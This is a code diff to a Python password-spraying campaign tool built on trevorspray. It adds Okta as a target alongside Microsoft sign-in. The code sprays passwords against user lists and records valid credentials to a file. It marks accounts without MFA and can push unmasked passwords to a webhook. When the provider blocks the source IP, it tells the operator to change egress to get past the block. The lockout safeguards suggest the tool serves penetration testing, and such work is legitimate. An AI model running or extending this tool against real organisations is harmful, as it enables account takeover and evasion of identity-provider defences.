@@ -86,9 +86,25 @@ def _num(x: float) -> str:
     return f"{x:g}"
 
 
+def is_okta(cfg: Dict) -> bool:
+    return cfg.get("target") == "okta"
+
+
+def check_host(cfg: Dict) -> str:
+    """The sign-in host the proxy check connects to."""
+    if is_okta(cfg):
+        return cfg["okta_org"]
+    return MSOL_HOST_V6 if cfg.get("ipv6", True) else MSOL_HOST_V4
+
+
+def tool_env(cfg: Dict) -> Dict[str, str]:
+    """Environment for trevorspray.  The okta module asks for the org at a prompt unless TREVOR_domain is set."""
+    return {"TREVOR_domain": cfg["okta_org"]} if is_okta(cfg) else {}
+
+
 def network_args(cfg: Dict) -> List[str]:
     args: List[str] = []
-    if cfg.get("ipv6", True):
+    if cfg.get("ipv6", True) and not is_okta(cfg):   # only the msol module has an IPv6 endpoint
         args.append("--prefer-ipv6")
     if cfg.get("subnet"):
         args += ["--subnet", cfg["subnet"], "--interface", cfg["interface"]]
@@ -101,7 +117,7 @@ def build_spray_command(cfg: Dict, base: List[str], users_file: str, password_fi
     # -v makes trevorspray log Microsoft's full error text, which is the only way
     # to tell an account lockout from a blocked source IP (both are AADSTS50053).
     cmd = list(base) + [
-        "-m", "msol", "-u", users_file, "-p", password_file, "--no-loot", "-v", "--threads", "1",
+        "-m", "okta" if is_okta(cfg) else "msol", "-u", users_file, "-p", password_file, "--no-loot", "-v", "--threads", "1",
         "--delay", _num(cfg["delay"]), "--timeout", _num(cfg.get("timeout", 10)),
     ]
     if cfg.get("jitter"):
@@ -142,6 +158,8 @@ class Campaign:
         self.clock = clock
         self.window = window
         self.base, self.env = tool_command_base(self.cfg)
+        self.env = dict(self.env, **tool_env(self.cfg))
+        self.target = self.cfg.get("target", "msol")
         self.interrupted = False
         self.streak = 0
         self.review_streak = 0
@@ -394,8 +412,7 @@ class Campaign:
             if self.wait_until(self.now() + delay, "Network error backoff"):
                 return True  # stop requested; the main loop handles it
             proxy = self.cfg.get("proxy") if not (self.cfg.get("direct") or self.cfg.get("subnet")) else None
-            target = MSOL_HOST_V6 if self.cfg.get("ipv6", True) else MSOL_HOST_V4
-            if not proxy or self.cfg.get("dry_run") or proxy_reachable(proxy, target):
+            if not proxy or self.cfg.get("dry_run") or proxy_reachable(proxy, check_host(self.cfg)):
                 return True
             detail = f"proxy {proxy} still unreachable"
         return False
@@ -441,7 +458,7 @@ class Campaign:
 
         def handle(line: str, live: bool) -> None:
             clean = C.strip_ansi(line).strip()
-            p = C.parse_spray_line(line, password, users_set)
+            p = C.parse_spray_line(line, password, users_set, self.target)
             st.log("TOOL " + clean)
             self.ui.raw(clean)
             if p.kind == "lock_detail":
@@ -543,7 +560,7 @@ class Campaign:
         user, outcome = p.user, p.outcome
         st.set_pair(user, idx, {"status": outcome, "code": p.code, "detail": p.detail, "ts": now})
         counters = st.data["counters"]
-        if outcome != C.UNCERTAIN:  # a real response from Microsoft: the network path works
+        if outcome != C.UNCERTAIN:  # a real response from the provider: the network path works
             self.network_failures = 0
         if outcome not in C.NOT_AN_ATTEMPT:
             self.ledger.record_attempt(user, now)
@@ -565,7 +582,7 @@ class Campaign:
             st.data["findings"].append(finding)
             st.append("creds.txt", f"{user}:{password}\t{p.code}\t{p.detail}\t{fmt_ts(now)}")
             self.ui.good(f"VALID {user}:{password}{code} {p.detail}")
-            self.ui.celebrate(user, password, p.code, p.detail, no_mfa=p.code == "HTTP200")
+            self.ui.celebrate(user, password, p.code, p.detail, no_mfa=p.code in ("HTTP200", "OKTA_SUCCESS"))
             self.event("valid", f"Valid credential for {user}", user=user, code=p.code, detail=p.detail)
             secret = password if self.cfg.get("webhook_secrets") else mask(password)
             self.notifier.send("valid", f"VALID credential {user} : {secret}{code} - {p.detail}")
@@ -608,20 +625,23 @@ class Campaign:
         elif outcome == C.UNCERTAIN:
             counters["uncertain"] += 1
         elif outcome == C.IP_BLOCKED:
-            # Not the account: Microsoft is refusing this source IP.  Keep the user, retry the
+            # Not the account: the provider is refusing this source IP.  Keep the user, retry the
             # pair later, and pause so the operator can change egress.
+            who = "Okta" if self.target == "okta" else "Microsoft"
             counters["ip_blocked"] = counters.get("ip_blocked", 0) + 1
             st.append("ip-blocked.txt", f"{user}\tpassword #{idx + 1}\t{fmt_ts(now)}")
-            self.ui.warn(f"IP BLOCKED {user}{code} - Microsoft flagged the source IP; user kept, pair will be retried")
+            self.ui.warn(f"IP BLOCKED {user}{code} - {who} refused the source IP; user kept, pair will be retried")
             self.event("ip_blocked", f"Source IP blocked while spraying {user}", user=user, code=p.code)
-            self.notifier.send("ip_blocked", f"Source IP blocked by Microsoft (AADSTS50053) while spraying {user}")
+            self.notifier.send("ip_blocked", f"Source IP blocked by {who}{code} while spraying {user}")
+            why = ("AADSTS50053, malicious-IP block" if self.target != "okta"
+                   else "HTTP 403, probably ThreatInsight or a blocked network zone")
             result = ("safety", "ip_blocked",
-                      "Microsoft is blocking sign-ins from this source IP (AADSTS50053, malicious-IP block, "
-                      "not an account lockout). Change egress (e.g. a new trevorproxy IPv6 range) "
-                      "before resuming; the pair will be retried")
+                      f"{who} is blocking sign-ins from this source IP ({why}, not an account lockout). "
+                      "Change egress before resuming; the pair will be retried")
         elif outcome == C.THROTTLED:
             counters["throttled"] += 1
-            result = ("safety", "throttled", f"Microsoft throttling detected{code}: {p.detail}")
+            who = "Okta" if self.target == "okta" else "Microsoft"
+            result = ("safety", "throttled", f"{who} throttling detected{code}: {p.detail}")
         elif outcome == C.TENANT_ERROR:
             result = ("fatal", "tenant", f"{p.code} {p.detail} - check --domain")
         elif outcome == C.SKIPPED_PRIOR:
